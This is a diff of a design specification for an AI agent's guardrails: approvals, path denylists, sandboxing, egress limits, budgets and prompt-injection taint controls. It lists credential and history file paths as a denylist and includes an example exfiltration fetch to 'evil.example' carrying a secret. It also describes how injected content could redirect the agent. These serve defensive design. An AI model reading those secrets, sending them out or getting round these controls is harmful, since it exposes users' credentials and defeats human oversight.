+| -------------------- | --------------------------------------------------------------------------------------------- | ------------------------------------------------------ | ---------------------------------------------------------- | ------------------------------------------------------- | ------------------------------- | ----------------------------------------------------------------- |
+| `tool`               | `decide` → ask (any reason not listed below)                                                  | yes, `waiting_approval`                                | `allow-once`, `always-allow` (if offered), `deny`          | `any`; `local-desktop` for desktop session start (L23)  | 24 h / 30 min                   | call denied `approval_expired`; run `held(approval-expired)`      |
+| `instructions.write` | `decide` → ask with `persistent_instructions` (instruction files, git config, routines, L10 instruction changes) | yes                                   | `allow-once`, `deny`                                       | `any`                                                   | 24 h / 30 min                   | same as `tool`                                                    |
+| `egress`             | a blocked sandbox connection (§5.11)                                                          | yes                                                    | `allow-once`, `always-allow`, `deny`                       | `any`                                                   | 24 h / 30 min                   | same as `tool`                                                    |
+| `limit`              | a loop limit (§5.12)                                                                          | yes                                                    | `continue`, `stop`                                         | `any`                                                   | 24 h / 30 min                   | run `held(approval-expired)`                                      |
+| `budget`             | the run budget (§5.13)                                                                        | yes                                                    | `extend`, `stop`                                           | `any`                                                   | 24 h / 30 min                   | run `held(approval-expired)`                                      |
+| `memory.write`       | `remember` needing approval (steps 15–16; L11 §5.2)                                           | no: the tool returns `pending_approval`                | `allow-once`, `deny`                                       | `any`                                                   | 24 h / 30 min                   | proposal rejected (L11)                                           |
+| `memory.delete`      | `forget_memory` needing approval                                                              | no                                                     | `allow-once`, `deny`                                       | `any`                                                   | 24 h / 30 min                   | proposal rejected (L11)                                           |
+| `skill.write`        | `create_skill`/`revise_skill` needing approval (L12 §5.5); `payload` = proposed version       | no                                                     | `allow-once`, `deny`                                       | `any`                                                   | 24 h / 30 min                   | proposal rejected (L12)                                           |
+| `remote_call`        | a `remote-with-approval` procedure called by a device (L01, L24)                              | no run; the RPC is parked                              | `allow-once`, `deny`                                       | `local-desktop` (R30 device opt-in below)               | 10 min (no unattended variant)  | the parked call fails (L24 error code)                            |
+| `outcome_unknown`    | a step left `unknown` at boot (L06 §6.2, L08 §4.1)                                            | the run stays `interrupted` until every one is answered | `happened`, `run_again` (only `executor = koda`), `skip`   | `local-desktop`                                         | never                           | —                                                                 |
+
+Expiry values come from the `guardrails.approvalExpiry.*` settings (§2.5): attended 24 h (5 min–7
+d), unattended 30 min (5 min–24 h), remote call 10 min (1–60 min). Attended vs unattended is the
+run's `unattended` flag (§5.14). Agent input requests (`ask_user`, `request_decision`, L08 §5.9) use
+the same attended/unattended expiry. Every other document links to this table for these numbers.
+
+The kind of an approval that comes from `decide` follows the tool: persistence `memory` →
+`memory.write` (`forget_memory`: `memory.delete`); persistence `skill` → `skill.write`; otherwise a
+`persistent_instructions` reason → `instructions.write`; otherwise `tool`. `always-allow` is offered
+only on `tool` and `egress` approvals, and only when every reason offers it (§5.2). Limit approvals
+never create rules.
+
+#### 5.8.2 Lifecycle
+
+1. `decide` returns `ask` → in one transaction: `approvals` row (kind per §5.8.1),
+   `tool_calls.status = awaiting_approval` (blocking kinds), session event `approval.requested`,
+   domain event, audit row. For non-blocking kinds the tool runs in proposal mode instead and
+   returns `pending_approval` (L11, L12).
+2. The message projector appends a `decision` block to the current agent message: `id = apr_…`;
+   `title`/`description` keys by kind and reason (`approval.title.<kind>`, params `{ tool, agent }`);
+   `details` = action target (the full URL for `tainted_new_url`), risk classes, why (reason keys),
+   proposed rule, expiry, and "no sandbox" when §5.10 applies; `options` per §5.8.1.
+3. L25 creates an `InboxItem` (`kind: 'decision'`, `approvalId`, `href` to the message, `source` =
+   conversation label or task key, `detail` = one "what will happen" line per detail) and notifies
+   per user preferences.
 4. The run is `waiting_approval` (L06) once every call of the step is decided or waiting; other
    allowed calls of the step still run. Max 8 pending approvals per run.
-5. Answer → `approval.resolved`; `allow-once` runs the call; `always-allow` also inserts the rule
-   and a `guardrail_first_use` row; `deny` returns `guardrail.denied` (`user_denied`) to the model.
-   The inbox item resolves and the decision block shows `resolvedOptionId`.
-6. **Expiry = deny and hold**: the call is denied with `approval_expired`, the run goes to
-   `held: approval-expired` (L06) without calling the model again, and the inbox item changes to
-   "Approval expired" with **Retry** (`approvals.retry`), **Continue without it**
-   (`approvals.continueWithout`) and **Stop**. Nothing is ever auto-allowed.
+5. Answer → `approval.resolved`; `allow-once` runs the call (L08 §5.3 step 5); `always-allow` also
+   inserts the rule and a `guardrail_first_use` row; `deny` returns `guardrail.denied`
+   (`user_denied`) to the model; `continue`/`extend` resume the run; `stop` stops it (L06). The
+   inbox item resolves and the decision block shows `resolvedOptionId`.
+6. **Expiry = deny and hold** (blocking kinds): the call is denied with `approval_expired`, the run
+   goes to `held(approval-expired)` without calling the model again, and the inbox item changes to
+   "Approval expired" with **Retry** (`approvals.retry` → `waiting_approval`), **Continue without
+   it** (`approvals.continueWithout` → `queued`) and **Stop**. Nothing is ever auto-allowed.
 
-| Expiry         | Default | Range      |
-| -------------- | ------- | ---------- |
-| Attended run   | 24 h    | 5 min–7 d  |
-| Unattended run | 30 min  | 5 min–24 h |
+#### 5.8.3 Who may answer
 
-Devices may answer `allow-once` and `deny`; `always-allow` from a device is refused with
-`approval.forbidden_principal` and hidden there. `request_secret` cards are never answerable remotely
-(L03).
+- `answerable_by = 'any'`: `local-desktop`, or a device with scope `approve` (L24). Devices may
+  answer `allow-once`, `deny`, `continue`, `extend`, `stop`. `always-allow` from a device creates the
+  rule with `status = 'pending_confirmation'`: the single action proceeds at once, the rule is not
+  evaluated until `local-desktop` confirms it (`guardrails.confirmRule`), and the desktop shows it
+  as a pending rule. `ruleEdit` is local-only.
+- `answerable_by = 'local-desktop'`: only `local-desktop`; any other principal gets
+  `approval.forbidden_principal` and sees the card read-only ("Answer on your computer").
+  Exception for `remote_call` (R30): the device that made the call may answer when it has the
+  per-device "confirm with biometrics" opt-in and the answer carries a WebAuthn user-verification
+  assertion that L24 verifies (`userVerification`); no other device can.
+- `request_secret` forms are not approvals; they are answered only at `local-desktop` (L03).
 
-### 5.9 Directory scope
+### 5.9 Directory scope, denylist and path checks
 
-| Root                                      | Read                    | Write                                              | Source                                                    |
-| ----------------------------------------- | ----------------------- | -------------------------------------------------- | --------------------------------------------------------- |
-| Agent `outputDir`                         | yes                     | yes                                                | `AgentStorage.outputDir` (default `~/Koda/agents/<slug>`) |
-| `extraDirs` with `access: 'read'`         | yes                     | no                                                 | `AgentStorage.extraDirs`                                  |
-| `extraDirs` with `access: 'write'`        | yes                     | yes                                                |                                                           |
-| Session worktree (coding sessions)        | yes                     | yes                                                | L20                                                       |
-| Repository root of that worktree          | yes                     | no (`.git` internals never writable by file tools) | L20                                                       |
-| Run temp dir `<dataDir>/tmp/runs/<runId>` | yes                     | yes                                                | deleted 24 h after the run ends                           |
-| Loaded skill folders                      | yes (`read_skill_file`) | no                                                 | L12                                                       |
+L09 owns the path-check algorithm and the denylist; L03 §5.7 and every file-touching module (L08,
+L13, L14) link here. All failures use the `guardrail.*` namespace.
 
-`restrictToOutputDir: true` denies writes outside the write roots (step 3); `false` makes them
+| Root                                   | Read                    | Write                                            | Source                                                    |
+| -------------------------------------- | ----------------------- | ------------------------------------------------ | --------------------------------------------------------- |
+| Agent `outputDir`                      | yes                     | yes                                              | `AgentStorage.outputDir` (default `~/Koda/agents/<slug>`) |
+| `extraDirs` with `access: 'read'`      | yes                     | no                                               | `AgentStorage.extraDirs`                                  |
+| `extraDirs` with `access: 'write'`     | yes                     | yes                                              |                                                           |
+| Session worktree (coding sessions)     | yes                     | yes, except any `.git` directory or file (step 4) | L20                                                       |
+| Repository root of that worktree       | yes                     | no                                               | L20                                                       |
+| Run temp dir (OS temp, mode 0700)      | yes                     | yes                                              | path and retention in L02 §5.1; it is the child `TMPDIR`  |
+| Loaded skill folders                   | yes (`read_skill_file`) | no                                               | L12                                                       |
+
+`restrictToOutputDir: true` denies writes outside the write roots (step 5); `false` makes them
 `write outside write roots` in the base table. Roots are stored as realpaths; on a host they are
 host paths.
 
-**Denylist** (read and write, every mode, every tool and the sandbox profile; the user can add, not
-remove): Koda's data directory (`koda.db*`, blobs, vault, logs, trash, jobs, browser profiles) except
-the run temp dir; `~/.ssh ~/.gnupg ~/.aws ~/.azure ~/.config/gcloud ~/.kube ~/.docker/config.json
-~/.netrc ~/.npmrc ~/.pypirc ~/.git-credentials ~/.config/gh ~/.config/glab-cli ~/.claude
-~/.claude.json ~/.codex ~/.config/github-copilot ~/.gemini ~/.local/share/keyrings
-~/Library/Keychains`, browser profile directories, `%APPDATA%\Microsoft\Credentials`,
-`%LOCALAPPDATA%\Microsoft\Vault`, `/etc/shadow`, `/etc/sudoers`. An `outputDir` or extra dir inside
-the denylist is refused when saved (L10).
+**Git internals.** File tools never write, move or delete inside a `.git` directory (or the gitdir a
+`.git` file points to): step 4 denies it. Git state changes only through the git tools (L08 §5.12).
+The sandbox profile (§5.10) denies writes to `<gitdir>/config`, `<gitdir>/config.worktree`,
+`<gitdir>/hooks/**`, `<gitdir>/info/**` and the same paths under `<gitdir>/modules/**`; the rest of
+the gitdir stays writable so `git commit` in a shell works. A shell line that sets git configuration
+(`git config` with a key and a value, `--add`, `--replace-all`, `--unset`, `-e`) or redirects into a
+`.git` directory gets class `execute` and reason `persistent_instructions` (step 17).
 
-**Path checks** for every path argument:
+**Denylist** (read and write, every mode, every tool and the sandbox profile; the user can add
+entries through `guardrails.denylistExtra` but cannot remove built-in ones):
 
-1. Make absolute against the session working root; reject NUL, length > 4,096, and on Windows
-   `\\?\` prefixes, device names (`CON`, `NUL`, …), alternate data streams and UNC paths outside
-   roots.
-2. `realpath` of the deepest existing ancestor, then append the remaining components; `..` among
-   them is rejected.
+| Group       | Paths                                                                                                                                                                                                                                                                                                                                                                                      |
+| ----------- | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
+| Koda        | the data directory and everything in it (L02 §5.1: database, blobs, vault, logs, trash, shell-job logs, CLI homes, browser profiles); other Koda data dirs (`Koda Dev`, `koda-core`)                                                                                                                                                                                                         |
+| Credentials | `~/.ssh`, `~/.gnupg`, `~/.aws`, `~/.azure`, `~/.config/gcloud`, `~/.kube`, `~/.docker/config.json`, `~/.netrc`, `~/.npmrc`, `~/.pypirc`, `~/.git-credentials`, `~/.config/gh`, `~/.config/glab-cli`, `~/.config/op`, `~/.password-store`, `~/.cargo/credentials`, `~/.cargo/credentials.toml`, `~/.terraform.d`, `~/.terraformrc`, `~/.vault-token`, `~/.local/share/keyrings`, `~/Library/Keychains`, `%APPDATA%\Microsoft\Credentials`, `%APPDATA%\Microsoft\Protect`, `%LOCALAPPDATA%\Microsoft\Vault`, 1Password and Bitwarden app data, `/etc/shadow`, `/etc/sudoers` |
+| Agent CLIs  | `~/.claude`, `~/.claude.json`, `~/.codex`, `~/.copilot`, `~/.config/github-copilot`, `~/.gemini`, `~/.grok`                                                                                                                                                                                                                                                                                |
+| Histories   | `~/.bash_history`, `~/.zsh_history`, `~/.local/share/fish/fish_history`, `~/.python_history`, `~/.node_repl_history`, `~/.psql_history`, `~/.mysql_history`, `~/.sqlite_history`, PowerShell `PSReadLine` history                                                                                                                                                                         |
+| Browsers    | Chrome, Chromium, Edge, Brave, Firefox and Safari profile directories                                                                                                                                                                                                                                                                                                                      |
+
+`.env*` files inside roots are not denied; reading them asks (step 18). An `outputDir` or extra dir
+inside the denylist is refused when saved (L10).
+
+**Path checks** for every path argument (local; hosts below):
+
+1. Make absolute against the session working root and normalise to NFC; reject NUL, length >
+   4,096, and on Windows `\\?\` prefixes, device names (`CON`, `NUL`, …), alternate data streams and
+   UNC paths outside roots (`guardrail.invalid_path`).
+2. `realpath` of the deepest existing ancestor (Windows: resolves junctions and reparse points),
+   then append the remaining components; `..` among them is rejected.
 3. Compare component-wise (case-insensitively on macOS and Windows) with realpathed roots and the
-   denylist.
+   realpathed denylist (`guardrail.outside_scope`, `guardrail.denylisted_path`).
 4. Open the final component with `O_NOFOLLOW` (Windows: reject reparse points); re-resolve the
    opened handle's path (`/proc/self/fd/N` on Linux, `F_GETPATH` on macOS,
-   `GetFinalPathNameByHandleW` on Windows) and abort with `guardrail.scope_race` if it left scope.
+   `GetFinalPathNameByHandleW` on Windows) and also compare `dev`/`ino` of the handle with a fresh
+   `lstat`; abort with `guardrail.scope_race` if the handle left scope or they differ. The handle
+   check catches a swapped parent directory, which an `lstat` comparison alone does not.
 5. Writes go to an `O_EXCL` temp file in the same directory, `fsync`, re-verify the directory
-   handle, then rename. A target with `st_nlink > 1` is replaced by rename, never written in place.
-   Directories are created one component at a time, each verified.
+   handle, then rename. A target with `st_nlink > 1` is replaced by rename, never written in place,
+   so the other link keeps its content. Directories are created one component at a time, each
+   verified.
 6. Listing, search and recursive delete use `lstat` and never follow symlinks.
 
 On SSH hosts (agentless mode) steps 1–3 use SFTP `realpath`/`lstat`; step 4 has no handle-path
@@ -459,179 +704,307 @@ equivalent, so the host sandbox is the boundary there (labelled `partial`).
 
 ### 5.10 Process sandbox
 
-| Target                | Mechanism                                                                                   | Filesystem                                                          | Network                               | Security boundary                                           |
-| --------------------- | ------------------------------------------------------------------------------------------- | ------------------------------------------------------------------- | ------------------------------------- | ----------------------------------------------------------- |
-| macOS                 | `@anthropic-ai/sandbox-runtime` (Seatbelt)                                                  | write: write roots + run temp; read: everything except the denylist | only through the egress proxy (§5.11) | yes (library is beta; labelled "best effort")               |
-| Linux                 | `sandbox-runtime` (bubblewrap); needs `bwrap` and unprivileged user namespaces              | same                                                                | network namespace + egress proxy      | yes when available                                          |
-| Windows               | none by default; `sandbox-runtime` Windows (alpha) opt-in after a one-time elevated install | —                                                                   | not enforced                          | **no** — labelled "Commands run with your full user rights" |
-| SSH host, agentless   | `bwrap` on the host when present                                                            | same, host paths                                                    | host-side proxy                       | yes when available, else no                                 |
-| SSH host, remote Core | the remote Core applies its own OS row                                                      |                                                                     |                                       |                                                             |
-| CLI runtimes          | the CLI process itself is wrapped (§5.18)                                                   | write roots + the CLI's config dir                                  | egress list + the CLI's API hosts     | as per OS row                                               |
+| Target                | Mechanism                                                                                   | Network                               | Security boundary                                           |
+| --------------------- | ------------------------------------------------------------------------------------------- | ------------------------------------- | ----------------------------------------------------------- |
+| macOS                 | `@anthropic-ai/sandbox-runtime` (Seatbelt)                                                  | only through the egress proxy (§5.11) | yes (library is beta; labelled "best effort")               |
+| Linux                 | `sandbox-runtime` (bubblewrap); needs `bwrap` and unprivileged user namespaces              | network namespace + egress proxy      | yes when available                                          |
+| Windows               | none by default; `sandbox-runtime` Windows (alpha) opt-in after a one-time elevated install | not enforced                          | **no** — labelled "Commands run with your full user rights" |
+| SSH host, agentless   | `bwrap` on the host when present                                                            | host-side proxy                       | yes when available, else no                                 |
+| SSH host, remote Core | the remote Core applies its own OS row                                                      |                                       |                                                             |
+| CLI runtimes          | per L05 §5.9 (whether Koda wraps the CLI is decided there)                                  | per L05 §5.9                          | per L05 §5.9                                                |
+
+**Filesystem scope of a sandboxed process.** Write: the write roots of §5.9 (minus git internals)
+and the run temp dir. Read: the read roots of §5.9, the run temp dir, and **toolchain paths** —
+system directories (`/usr`, `/bin`, `/sbin`, `/lib*`, `/opt`, `/etc` minus the denylist,
+`/System`, `/Library` minus `~/Library/Keychains`, `/Applications`, `/nix/store`, Homebrew prefixes),
+user toolchain installs (`~/.local/bin`, `~/.nvm`, `~/.volta`, `~/.fnm`, `~/.bun`, `~/.deno`,
+`~/.pyenv`, `~/.rbenv`, `~/.rustup`, `~/.cargo/bin`, `~/go/bin`, `~/.sdkman`), the user's git
+configuration files (`~/.gitconfig`, `~/.config/git/`), and package caches (`~/.npm`,
+`~/.cache/pip`, `~/.cache/pnpm`, `~/Library/Caches/pnpm`, `~/.yarn/berry/cache`, `~/.m2/repository`,
+`~/.gradle/caches`, `~/go/pkg/mod`, `~/.cargo/registry`), which are also writable. The rest of the
+home directory (other repositories, `~/.config/*`, documents) is **not** readable. The user adds
+read paths with `guardrails.sandboxReadExtra`. The denylist applies inside every one of these.
 
 Fail closed: on macOS and Linux, if the sandbox cannot start, `execute` is denied
-(`sandbox_unavailable`) until the user turns on `allowUnsandboxed` (Settings, local-only, default
-off; default on for Windows, where no sandbox exists). Without an active sandbox: read-only
-classification is off, unattended `execute` always asks, egress for shell is not enforced, and every
-`execute` approval card carries the "no sandbox" detail.
+(`sandbox_unavailable`, step 9) with a reason key (`bwrap_missing`, `userns_restricted`,
+`seatbelt_failed`) until the user turns on `allowUnsandboxed` (Settings, local-only, default off;
+default on for Windows, where no sandbox exists). On Ubuntu 23.10 and later, AppArmor restricts
+unprivileged user namespaces; the first time Koda meets `userns_restricted` it shows the
+`guardrails.sandbox.ubuntu_userns` message with the two fixes the packaging owner documents (L29:
+the AppArmor profile the `deb` installs, or the documented sysctl) and the option to continue
+without a sandbox.
+
+Without an active sandbox: read-only classification is off, unattended `execute` always asks,
+egress for shell is not enforced, and every `execute` approval card carries the "no sandbox"
+detail. **Acknowledgement**: on a target without an active sandbox, turning `allowUnsandboxed` on,
+choosing `full-access`, or creating an `applies_unattended` rule requires a one-time
+acknowledgement (`guardrail_state.unsandboxed_ack_at`) of the text
+`guardrails.unsandboxed.ack`: an approved command runs with the user's full rights and can read or
+change Koda's own data, including these guardrails (§7). Until acknowledged, the effective mode is
+capped at `auto-edit` there and `applies_unattended` rules are refused
+(`guardrail.unsandboxed_ack_required`).
 
 ### 5.11 Egress
 
 - Sandboxed processes reach the network only through a Core-run HTTP/SOCKS proxy that allows the
-  union of: the default list (`registry.npmjs.org registry.yarnpkg.com pypi.org
-files.pythonhosted.org crates.io static.crates.io index.crates.io proxy.golang.org sum.golang.org
-rubygems.org repo.maven.apache.org github.com codeload.github.com objects.githubusercontent.com
-gitlab.com`), the hosts of the session repo's remotes, and user entries (global, agent, repo).
+  union of the default list, the hosts of the session repo's remotes, and user entries (global,
+  agent, repo). Every entry has a class:
+
+  | Class           | Meaning                                                                                       | Default hosts                                                                                                                                                                       |
+  | --------------- | --------------------------------------------------------------------------------------------- | ----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------- |
+  | `fetch-only`    | serves downloads only; does not accept uploads with credentials a command can carry           | `pypi.org files.pythonhosted.org static.crates.io index.crates.io proxy.golang.org sum.golang.org repo.maven.apache.org codeload.github.com objects.githubusercontent.com`          |
+  | `write-capable` | accepts uploads, pushes or publishes (anyone's token works), or its capability is unknown     | `registry.npmjs.org registry.yarnpkg.com crates.io rubygems.org github.com gitlab.com`; the session repo's remotes; every user entry unless the user marks it `fetch-only`           |
+
+- **Tainted or unattended runs** get only `fetch-only` hosts (plus user entries marked
+  `fetch-only`). A `write-capable` host is reachable there only after an `egress` approval for that
+  run. Attended, untainted runs get both classes. The classification is reviewed every release;
+  a host whose upload capability is not established is `write-capable`.
 - A blocked connection is recorded (`egress.blocked`) and listed in the tool result as
-  `blocked_hosts`; Koda then raises an `egress` approval "Allow network access to <host>": Allow once
-  (this run), Always allow (adds a `repo` or `agent` entry), Deny.
+  `blocked_hosts`; Koda then raises an `egress` approval "Allow network access to <host>": Allow
+  once (this run), Always allow (adds a `repo` or `agent` entry; not offered in tainted or
+  unattended runs for `write-capable` hosts), Deny.
+- The egress proxy reports, per process group, whether any connection was made; L08 uses it for
+  shell taint (§5.15).
 - Native network tools (`web_fetch`, `web_search`, integrations, MCP over HTTP, forge APIs) are not
-  bound by this list; they are bound by the L03 SSRF guard and the taint host rule (step 20).
+  bound by this list; they are bound by the L03 SSRF guard and, while tainted, the URL rule (step
+  23).
 
 ### 5.12 Loop limits
 
-| Limit                                                   | Default                                                     | Range     | When reached                                       |
-| ------------------------------------------------------- | ----------------------------------------------------------- | --------- | -------------------------------------------------- |
-| Steps per run (model calls + tool calls)                | 200                                                         | 10–2,000  | `limit` approval "Continue for another 200 steps?" |
-| Wall time per attended run                              | 60 min                                                      | 1–480 min | `limit` approval                                   |
-| Wall time per unattended run                            | 30 min                                                      | 1–240 min | `limit` approval (expires → held)                  |
-| Identical consecutive calls (same tool + `args_digest`) | 3 run; the 4th returns `guardrail.repeated_call` unexecuted | 2–10      | —                                                  |
-| `guardrail.repeated_call` results in one run            | 3                                                           | 1–10      | run fails `loop_detected`                          |
-| Consecutive failed tool calls                           | 10                                                          | 3–50      | `limit` approval                                   |
+| Limit                                                   | Value                                                                                                                         | When reached                                               |
+| ------------------------------------------------------- | ----------------------------------------------------------------------------------------------------------------------------- | ---------------------------------------------------------- |
+| Steps per run (model calls + tool calls)                | the agent's `max_steps_per_run` (L10 §2 owns the default and range)                                                           | `limit` approval "Continue for another N steps?"           |
+| Wall time per attended run                              | the agent's `max_run_minutes` (L10 §2)                                                                                        | `limit` approval                                           |
+| Wall time per unattended run                            | `min(agent max_run_minutes, automation max run time (L18), guardrails.limits.unattendedRunMinutes)`; setting 30 min (1–240) | `limit` approval (expires → `held(approval-expired)`)      |
+| Identical consecutive calls (same tool + `args_digest`) | `identicalCalls` = 3 run; the next returns `guardrail.repeated_call` unexecuted (2–10)                                       | —                                                          |
+| `guardrail.repeated_call` results in one run            | `repeatedCallResults` = 3 (1–10)                                                                                              | run fails `loop_detected`                                  |
+| Consecutive failed tool calls                           | `consecutiveFailures` = 10 (3–50)                                                                                            | `limit` approval                                           |
 
-Limit approvals never create rules. Durations use the monotonic clock within a process and
-persisted start times across restarts.
+Wall time counts only time in `running`; time in `waiting_*`, `held` and `paused` does not count.
+The automation editor (L18) cannot set a value above `unattendedRunMinutes`. Limit approvals never
+create rules. Durations use the monotonic clock within a process and persisted start times across
+restarts.
 
-### 5.13 Budgets and holds
+### 5.13 Budgets
 
-| Scope               | Default                                                          | Range                 | Period                               |
-| ------------------- | ---------------------------------------------------------------- | --------------------- | ------------------------------------ |
-| Per run             | 5,000,000 µUSD ($5)                                              | $0.01–$1,000, or off  | the run                              |
-| Per agent per day   | 25,000,000 µUSD ($25)                                            | $0.01–$10,000, or off | calendar day in the user's time zone |
-| Workspace per month | off; set from the Reports budget card (`budget.monthlyLimitUsd`) | $1–$1,000,000         | calendar month                       |
+**Seeded rows and ranges** (the only place these numbers are defined):
 
-Before every model call and every priced tool call, `projected = spent (L21 ledger, including
-estimated rows) + maximum cost of the next call` (input tokens × input price + max output tokens ×
-output price, L04 price rules). If `projected` exceeds any limit, the run goes `held: budget` (L06),
-`budget.exceeded` is emitted and a `budget` approval offers **Allow $X more for this run**
-(`guardrails.extendRunBudget`, X = the run limit) or **Stop**. Agent-day and workspace-month holds
-resume only after the user raises the limit or the period rolls over and the user presses Resume.
-Runtimes that report no cost (subscriptions without a cost source, L21) cannot be budgeted; the UI
-shows "Budget not enforced: cost unknown". CLI runtimes that report cost are stopped by a hard kill
-(interrupt, then process-group kill after 10 s) when a limit is crossed.
+| Scope             | Seeded default                                                     | Basis default | Range (money)          | Period                               |
+| ----------------- | ------------------------------------------------------------------ | ------------- | ---------------------- | ------------------------------------ |
+| `run`             | 5,000,000 µUSD ($5) and `limit_tokens` 2,000,000, enabled          | `equivalent`  | $0.01–$1,000           | the root run and all its descendants |
+| `agent-day`       | 25,000,000 µUSD ($25), enabled, `agent_id` NULL (every agent)      | `billable`    | $0.01–$10,000          | calendar day in the user's time zone |
+| `workspace-month` | none (off) until set from the Reports budget card                  | `billable`    | $1–$1,000,000          | calendar month in the user's zone    |
 
-### 5.14 Capped mode for unattended runs
+`limit_tokens` range: 100,000–100,000,000. A per-agent row (`agent_id` set) overrides the default
+row of its scope for that agent. Setting or removing a budget is `local-only`.
 
-A run is **unattended** when its initiating principal is `webhook:*`, `system` (schedule, event,
-automation, routine) or `device:*`.
+**Basis.** `billable` counts money actually charged (`billable_micro`, L21 §2.1: API keys).
+`equivalent` counts `cost_micro` including the API-equivalent cost of subscription rows (L21 §5.3);
+local models count 0 in both. So subscription CLI runs **are** bounded by the run budget
+(`equivalent`), and are not counted in the money-oriented day and month budgets.
+
+**Unpriced calls.** Ledger rows with `cost_micro` NULL (custom endpoints without a price rule,
+unknown models, runtimes that report tokens but no cost) count 0 money; their input + output tokens
+count against the run's `limit_tokens`, and crossing it has the same effect as crossing the money
+limit. Runtimes that report no usage at all are bounded by L05 §5.9's duration cap.
+
+**Spend and attribution.** Spend comes from L21 `usage.spend` (which reads `usage_hourly` for day
+and month and includes estimated in-flight rows). Every ledger row a run causes counts for that
+run's root run, including workers, sub-agents, compaction and tool-model calls (L21 attributes
+them through `root_run_id`).
+
+**Evaluation.** Before every native model call and every priced tool call:
+`projected = spent + max cost of the next call`, where max cost = input tokens × input price +
+the request's `maxOutputTokens` × output price (L04 price rule); for an unpriced model the same
+token sum is compared with `limit_tokens`. On every `usage.recorded` L09 updates `budget_state`:
+crossing `warn_ratio` emits `budget.warned` once per period; crossing the limit emits
+`budget.exceeded` once per period.
+
+**Effects.**
+
+| Crossed                                 | Native runtime (before the call)                                                                                                                       | External runtime (after `usage.reported`)                              |
+| --------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------------------------------ | ---------------------------------------------------------------------- |
+| `run` (money or tokens)                 | run → `waiting_approval` with a `budget` approval: **Allow $X more** (`extend`: X = the run limit, and the token limit again, added to `run_budget_extensions`) or **Stop** | hard kill with L05 §5.12 timings, then the same `budget` approval     |
+| `agent-day` or `workspace-month`        | run → `held(budget)`; no approval. Back to `queued` when the limit is raised above spend or the budget is disabled; after the period rolls over the run stays held until the user resumes it | hard kill, then the same hold                                         |
+
+The UI says for external runtimes "Budgets stop the CLI after the turn that crosses them" (L05).
+
+### 5.14 Unattended policy
+
+A run is **unattended** when its root run was initiated by `system` (schedule, event, automation,
+routine, workflow rule) or `webhook:*`, including **Run now** of an automation or routine (its
+instruction was written ahead of time and no one watches the conversation). Delegated, worker and
+agent-task runs inherit `unattended` from their root run. Runs a person starts from the desktop or a
+paired device are attended; device-started runs are capped at `auto-edit` (§5.1).
 
 | Aspect                                       | Attended      | Unattended                                                                                               |
 | -------------------------------------------- | ------------- | -------------------------------------------------------------------------------------------------------- |
-| Effective mode ceiling                       | as chosen     | `auto-edit` (`full-access` is never used)                                                                |
-| `execute send spend delete publish computer` | base table    | always ask (step 19), except allow rules with `applies_unattended`; never for `spend` or opaque commands |
-| Approval expiry                              | 24 h          | 30 min                                                                                                   |
-| Wall-time limit                              | 60 min        | 30 min                                                                                                   |
-| Tainted at start                             | no            | `webhook:*` and event triggers: yes (payload); schedule and device: no                                   |
-| Rules created from cards                     | attended-only | —                                                                                                        |
+| Effective mode ceiling                       | as chosen     | `auto-edit`, or lower per runtime (L05 §5.7); `full-access` is never used                                |
+| `execute send spend delete publish computer` | base table    | always ask (step 22), except allow rules with `applies_unattended`; never for `spend` or opaque commands |
+| Approval expiry                              | §5.8.1        | §5.8.1                                                                                                   |
+| Wall-time limit                              | §5.12         | §5.12                                                                                                    |
+| Egress                                       | both classes  | `fetch-only` only (§5.11)                                                                                |
+| Tainted at start                             | no            | `webhook:*` and event triggers: yes (payload); schedule, routine and Run now: no                         |
+| Rules created from cards                     | yes           | no (`always-allow` not offered)                                                                          |
 
-`applies_unattended` can be set only by `local-desktop` in Settings (or the automation editor,
-L18), never from an approval card, so a nightly "run tests and post to #eng" works only after the
+`applies_unattended` can be set only by `local-desktop` in Settings or in the automation editor
+(L18), never from an approval card, so a nightly "run tests and post to #eng" works only after the
 user explicitly allows `npm test` and the `#eng` recipient for unattended use.
+
+**Automation recipient rules.** In the automation editor the user may add `recipient` allow rules
+with `automation_id` set and `applies_unattended = 1` (source `automation_editor`). Such a rule
+applies only to runs of that automation, and a `send` matching it is exempt from step 14 (tainted)
+as well as step 22 — this is how an event automation replies to a fixed channel without waiting.
 
 ### 5.15 Taint and persistent prompt-injection controls
 
-Taint sources (§4.3): results of `taints` tools (L08 §5.5); webhook and event payloads; messages
-from external-instruction principals; files read outside every root; knowledge snippets from links
-or connected sources; posts in a channel by a tainted session; results of tainted child sessions;
-MCP prompts and resources. Not sources: the user's messages, files inside roots, uploads (the user
-chose them), memory and skills (writes after taint required approval, so stored content is
-user-reviewed).
+**Taint sources** (→ `tainted`, §4.3):
 
-Effects while tainted:
+- results of tools with `taints` (L08 §5.5), including `shell` results when the egress proxy saw a
+  connection from the command's process group or the command ran without an active sandbox, and
+  `read_tool_output`/`job_output` pages of a result that was untrusted;
+- webhook and event payloads; messages from external-instruction principals;
+- files read outside every root; files with a `tainted_files` mark whose sha256 still matches;
+- knowledge snippets from items whose origin is `url`, `git` (remote or local-path repositories) or
+  `connector`, and any item with `force_taint` on (L13; R11);
+- posts in a channel by a tainted session; results of tainted child sessions; MCP prompts and
+  resources; MCP App frame calls (§5.6.5).
 
-1. Sensitive classes ask (step 11) with Allow once / Deny only.
-2. **Protected writes** ask (step 12): `remember`, `forget_memory`, `create_skill`, `revise_skill`,
-   routine tools, and file writes to instruction files: `AGENTS.md CLAUDE.md GEMINI.md
-.cursorrules .cursor/rules/** .claude/** .agents/** .codex/** .github/copilot-instructions.md`
-   and skill folders. The approved write stores provenance `{ sessionId, runId, stepId,
-taintSources, approvalId, approvedBy }` (L11, L12).
-3. Native fetches may reach only `run_hosts` (search-result hosts, URLs the user wrote, hosts fetched
-   before the taint) plus the egress list and the integration's own API hosts; others ask (step 20).
-   This closes "fetch `evil.example/?d=<secret>`" taken from injected text.
+**Exposure sources** (→ `exposed`, work#15): knowledge snippets from files and folders the user
+added from their own disk without `force_taint`, and attachments the user uploaded. They do not make
+sensitive classes ask, but persistent writes do (step 15).
 
-Independent of taint: agent writes to **workspace** memory always ask (step 13); routines and
-instruction-file writes ask below `full-access` (step 14); writes to `.github/workflows/**`,
-`.gitlab-ci.yml`, `.git/hooks/**`, `.husky/**` add class `execute`; no tool can change instructions,
-permissions, grants, rules, egress, budgets or the kill switch (L08 §5.10). Imports of skills,
